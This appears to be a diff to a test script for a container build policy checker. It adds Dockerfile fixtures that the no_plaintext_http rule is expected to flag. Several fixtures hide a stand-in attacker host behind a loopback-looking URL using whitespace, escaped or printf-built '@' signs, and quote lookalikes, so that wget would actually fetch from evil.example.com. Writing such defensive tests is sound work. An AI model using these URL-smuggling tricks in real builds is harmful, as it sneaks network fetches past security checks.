@@ -32,7 +32,11 @@
 #     fails transport-violations or transport-near-misses;
 #   - removing the *_proxy exemption in transport.rego fails transport-near-misses;
 #   - cutting a URL at a quote or backslash (as the URL pattern did before it read dequoted
-#     words) fails transport-loopback-quoting;
+#     words) fails transport-loopback-quoting; cutting its authority at whitespace (reading
+#     only the words of a line inside one argument) fails transport-loopback-whitespace;
+#     ending the loopback host only at / ? # or the end of the word fails
+#     transport-loopback-config-text, and accepting any text after it, or a "." after a host
+#     with no port, fails transport-loopback-config-lookalikes;
 #   - joining exec-form RUN arguments with plain spaces fails transport-exec-form;
 #   - reading only the RUN text as written (no word-by-word view) fails
 #     transport-quoted-options; removing RUN words' quotes with helpers.shell_word (no $'...'
@@ -483,6 +487,54 @@ ENV E1=http://localhost\@example.com/e
 ENV E2="http://localhost"@example.com/f
 # expect: [no_plaintext_http]
 ARG A1=http://localhost\:80@example.com/g
+USER 1001
+EOF
+
+# Whitespace inside one argument does not end the authority: wget reads the text before the @
+# as userinfo and connects to the host after it.
+run_case transport-loopback-whitespace policy-fixture <<'EOF'
+FROM registry.access.redhat.com/ubi9/ubi-minimal:9.5@sha256:a50731d3397a4ee28583f1699842183d4d24fadcc565c4688487af9ee4e13a44
+# expect: [no_plaintext_http]
+RUN wget -O /tmp/a "http://localhost @evil.example.com/a"
+# expect: [no_plaintext_http]
+RUN wget -O /tmp/b "http://localhost\ @evil.example.com/b"
+# expect: [no_plaintext_http]
+RUN wget -O /tmp/c $'http://localhost\t@evil.example.com/c'
+# expect: [no_plaintext_http]
+RUN wget -O /tmp/d "http://localhost:80 @evil.example.com/d"
+# expect: [no_plaintext_http]
+RUN ["wget", "-O", "/tmp/e", "http://localhost @evil.example.com/e"]
+# expect: [no_plaintext_http]
+ENV MIRROR="http://localhost @evil.example.com/simple"
+USER 1001
+EOF
+
+# Config text puts a quote, a printf \n, a < or a } right after a pathless loopback URL; that
+# ends the host, as long as nothing after it is or can make an @.
+run_case transport-loopback-config-text policy-fixture <<'EOF'
+FROM registry.access.redhat.com/ubi9/ubi-minimal:9.5@sha256:a50731d3397a4ee28583f1699842183d4d24fadcc565c4688487af9ee4e13a44
+RUN printf 'url=http://127.0.0.1:8080\n' > /etc/x.conf
+RUN printf '[main]\nproxy=http://127.0.0.1:3128\n' >> /etc/dnf/dnf.conf
+RUN echo -e "proxy=http://localhost:3128\n" > /etc/y.conf
+RUN printf 'server = "http://127.0.0.1:8080"\n' > /etc/x.toml
+RUN echo '{"registry":"http://localhost:5000"}' > /etc/x.json
+RUN curl -d '{"url":"http://localhost:8080"}' https://example.com/a
+ENV CFG='{"url":"http://localhost:8080"}'
+RUN echo '<url>http://localhost:8080</url>' > /etc/x.xml
+RUN sh -c "curl -fsS http://localhost:8080 || true"
+USER 1001
+EOF
+
+run_case transport-loopback-config-lookalikes policy-fixture <<'EOF'
+FROM registry.access.redhat.com/ubi9/ubi-minimal:9.5@sha256:a50731d3397a4ee28583f1699842183d4d24fadcc565c4688487af9ee4e13a44
+# expect: [no_plaintext_http]
+RUN printf 'url=http://localhost\x40evil.example.com/a\n' > /etc/a.conf
+# expect: [no_plaintext_http]
+RUN printf 'url=http://localhost%sevil.example.com/b\n' @ > /etc/b.conf
+# expect: [no_plaintext_http]
+RUN echo "url=http://localhost'.evil.example.com/c" > /etc/c.conf
+# expect: [no_plaintext_http]
+ENV CFG='{"url":"http://localhost:8080@evil.example.com"}'
 USER 1001
 EOF
 
